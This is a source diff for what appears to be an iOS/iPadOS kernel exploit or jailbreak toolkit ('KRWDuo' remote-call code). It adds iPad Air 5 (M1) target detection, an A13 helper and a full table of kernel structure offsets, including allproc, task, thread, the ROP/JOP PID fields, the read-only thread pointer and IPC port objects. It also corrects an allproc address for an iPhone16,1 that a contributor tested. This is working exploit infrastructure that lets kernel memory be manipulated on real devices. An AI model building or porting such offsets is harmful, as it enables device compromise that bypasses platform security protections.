@@ -404,7 +404,28 @@ typedef enum {
     KRWDuoRemoteCallTarget24A446H18Air,
     KRWDuoRemoteCallTarget24A446Phone15,
     KRWDuoRemoteCallTarget24A446Phone14Pro,
+    KRWDuoRemoteCallTarget24A446M1,
 } KRWDuoRemoteCallTarget;
+
+/* These run the A13 Legacy path (terminus_a13_legacy.m). From PR #163. */
+static inline int KRWDuoRemoteCallTargetIsA13(KRWDuoRemoteCallTarget target)
+{
+    switch (target) {
+        case KRWDuoRemoteCallTarget24B156A13:
+        case KRWDuoRemoteCallTarget24B119A13:
+        case KRWDuoRemoteCallTarget24B119A13Pro:
+        case KRWDuoRemoteCallTarget24B119A13_8:
+        case KRWDuoRemoteCallTarget24B156A13_1:
+        case KRWDuoRemoteCallTarget24B156A13Pro:
+        case KRWDuoRemoteCallTarget24B156A13_8:
+        case KRWDuoRemoteCallTarget24A446A13:
+        case KRWDuoRemoteCallTarget24A446A13Pro:
+        case KRWDuoRemoteCallTarget24A446A13_8:
+            return 1;
+        default:
+            return 0;
+    }
+}
 
 static inline int KRWDuoSystemValueEquals(const char *name,
                                           const char *expected)
@@ -419,7 +440,7 @@ static inline int KRWDuoSystemValueEquals(const char *name,
     return strcmp(value, expected) == 0;
 }
 
-// Like comparing kern.osversion, but iOS 27.0 phones whose kernel is identical
+// Like comparing kern.osversion, but iOS 27.0 devices whose kernel is identical
 // to 27.0.1 also match "24A446".
 static inline int KRWDuoOffsetsBuildEquals(const char *expected)
 {
@@ -683,6 +704,9 @@ static inline KRWDuoRemoteCallTarget KRWDuoRemoteCallCurrentTarget(void)
         } else if (KRWDuoSystemValueEquals("hw.machine", "iPhone12,8") &&
                    KRWDuoOffsetsBuildEquals("24A446")) {
             target = KRWDuoRemoteCallTarget24A446A13_8;
+        } else if (KRWDuoSystemValueEquals("hw.machine", "iPad13,17") &&
+                   KRWDuoOffsetsBuildEquals("24A446")) {
+            target = KRWDuoRemoteCallTarget24A446M1;
         } else {
             target = KRWDuoRemoteCallTargetUnsupported;
         }
@@ -2317,13 +2341,15 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
         }
         return &offsets;
     }
-    /* KRWDuoRemoteCallTarget24B156A17 — exact 24B156 globals; layout reference 24A446H18Phone16; unverified. */
+    /* KRWDuoRemoteCallTarget24B156A17 — iPhone16,1 and iPhone16,2. allproc from
+     * PR #163 by RyoKamui, who ran it on an iPhone16,1 (it replaces the 24A446
+     * address); iPhone16,2 is untested. rc_layout.m finds the slide field live. */
     if (target == KRWDuoRemoteCallTarget24B156A17) {
         static dispatch_once_t once;
         static KRWDuoRemoteCallOffsets offsets;
         dispatch_once(&once, ^{
             offsets = kKRWDuoRemoteCallOffsets24A94425;
-            offsets.allproc = UINT64_C(0xfffffff00b31da48);
+            offsets.allproc = UINT64_C(0xfffffff00b3b0640);
             offsets.pid_hash_descriptor = UINT64_C(0xfffffff00b3f02e8);
             offsets.platform_task_policy = 0;
             offsets.proc_pid_hash_link = 0xa0;
@@ -2844,6 +2870,85 @@ KRWDuoRemoteCallOffsetsForCurrentTarget(void)
             if (TerminusResolvedPidHashDescriptor) offsets.pid_hash_descriptor = TerminusResolvedPidHashDescriptor;
             if (TerminusResolvedPlatformTaskPolicy) offsets.platform_task_policy = TerminusResolvedPlatformTaskPolicy;
         });
+        return &offsets;
+    }
+    /* iPad Air 5 (iPad13,17, M1 / T8103, 24A446 and 24A437). Every field
+     * below was checked in the 24A446 iPad13,16_17 kernelcache. The 24A437
+     * kernel and AppleH11ANEInterface are byte-identical, so KRWOffsetsBuild
+     * aliases iPadOS 27.0 to this row. The M1 path uses the old validated
+     * layout; its TRO stack is covered by the 42-bit signature search. */
+    if (target == KRWDuoRemoteCallTarget24A446M1) {
+        static dispatch_once_t once;
+        static KRWDuoRemoteCallOffsets offsets;
+        dispatch_once(&once, ^{
+            offsets = kKRWDuoRemoteCallOffsets24A94425;
+            offsets.allproc = UINT64_C(0xfffffe000b574540);
+            offsets.pid_hash_descriptor = UINT64_C(0xfffffe000b5b3288);
+            offsets.platform_task_policy = UINT64_C(0xfffffe0007e00e28);
+
+            offsets.proc_list_next = 0x0;
+            offsets.proc_ro = 0x18;
+            offsets.proc_ro_ucred = 0x30;
+            offsets.proc_pid = 0x60;
+            offsets.proc_name = 0x56d;
+            offsets.proc_task = 0x768;
+            offsets.proc_pid_hash_link = 0xa0;
+            offsets.proc_uthlist = 0x90;
+            offsets.proc_sigacts = 0x190;
+            offsets.proc_sigmask = 0x548;
+            offsets.proc_sigignore = 0x54c;
+            offsets.proc_sigcatch = 0x550;
+
+            offsets.task_threads = 0x50;
+            offsets.task_map = 0x28;
+            offsets.task_itk_space = 0x310;
+            offsets.task_exc_guard = 0x5f4;
+            offsets.task_map_access_flags = 0x690;
+            offsets.task_shared_region_slide = 0x624;
+
+            offsets.vm_map_pmap = 0x58;
+            offsets.pmap_tte = 0x0;
+            offsets.pmap_ttep = 0x8;
+
+            offsets.thread_task_threads = 0x3f8;
+            offsets.thread_t_tro = 0x408;
+            offsets.thread_options = 0xc8;
+            offsets.thread_machine_flags = 0x100;
+            offsets.thread_control_port = 0x440;
+            offsets.thread_machine_user_state = 0x110;
+            offsets.thread_machine_kstackptr = 0x150;
+            offsets.thread_machine_cpu_data = 0x1b0;
+            offsets.thread_rop_pid = 0x1c0;
+            offsets.thread_jop_pid = 0x1c8;
+            offsets.thread_mutex_lck_mtx_data = 0x430;
+            offsets.thread_ctid = 0x4e0;
+            offsets.thread_mach_exc_os_reason = 0x3a8;
+            offsets.thread_mach_exc_type = 0x3ac;
+            offsets.thread_mach_exc_code = 0x3b0;
+            offsets.thread_mach_exc_subcode = 0x3b8;
+            offsets.thread_ipc_active = 0x423;
+            offsets.thread_ast = 0x424;
+            offsets.thread_size = 0x588;
+
+            offsets.cpu_active_thread = 0x30;
+            offsets.cpu_pending_ast = 0x4c;
+
+            offsets.thread_ro_owner = 0x0;
+            offsets.thread_ro_task = 0x28;
+            offsets.thread_ro_exc_actions = 0x30;
+            offsets.arm_kernel_saved_state_sp = 0x60;
+
+            offsets.ipc_space_table = 0x48;
+            offsets.ipc_entry_object = 0x0;
+            offsets.ipc_entry_size = 0x18;
+            offsets.ipc_port_kobject = 0x50;
+        });
+        if (TerminusResolvedThreadTROOffset) {
+            offsets.thread_t_tro = TerminusResolvedThreadTROOffset;
+        }
+        if (TerminusResolvedThreadROTaskOffset) {
+            offsets.thread_ro_task = TerminusResolvedThreadROTaskOffset;
+        }
         return &offsets;
     }
     return NULL;
